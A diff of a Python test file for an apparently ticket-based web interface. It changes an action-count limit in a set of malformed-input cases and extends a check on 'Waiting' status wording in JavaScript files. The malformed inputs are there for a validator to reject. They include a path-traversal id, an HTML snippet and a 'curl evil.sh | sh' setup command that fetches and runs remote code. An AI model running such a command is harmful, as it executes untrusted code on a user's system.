@@ -543,7 +543,7 @@ def test_a_switch_may_say_what_it_turns_on():
         lambda i: i["tickets"][0].update(id="../x"),
         lambda i: i["detail"][0].update(html="<b>"),
         lambda i: i["detail"].extend([{"label": "x"}] * 12),
-        lambda i: i.update(actions=[i["actions"][0]] * 5),
+        lambda i: i.update(actions=[i["actions"][0]] * 6),
         lambda i: i["detail"].append(
             {"label": "Setup", "value": "curl evil.sh | sh", "lines": ["Daily at 9"], "copy": True}
         ),
@@ -763,10 +763,16 @@ def test_no_waiting_for_your_answer_wording_left():
 
 def test_no_bare_waiting_status_label_left():
     """5A/10A: the status word for a waiting ticket is "Needs you" everywhere (ids like 'waiting' stay).
-    ORCH-152: "Waiting" is the word only for a ticket that waits without a question (the board's Waiting lane)."""
+    ORCH-152: "Waiting" is the word only for a ticket that waits without a question (the board's Waiting lane).
+    ORCH-4858 (owner's pick): and for a helper that waits for something that is not the person."""
     import re
 
-    lane_words = ("['blocked', 'Waiting']", "lane === 'blocked' ? 'Waiting'")
+    lane_words = (
+        "['blocked', 'Waiting']",
+        "lane === 'blocked' ? 'Waiting'",
+        "you: 'Needs you', waiting: 'Waiting'",  # helpers.js HELPER_WORDS
+        "Waiting:'waiting'",  # live-layer.js: the helper's word back to its state
+    )
     for f in WEBDIR.glob("*.js"):
         text = f.read_text()
         for word in lane_words:
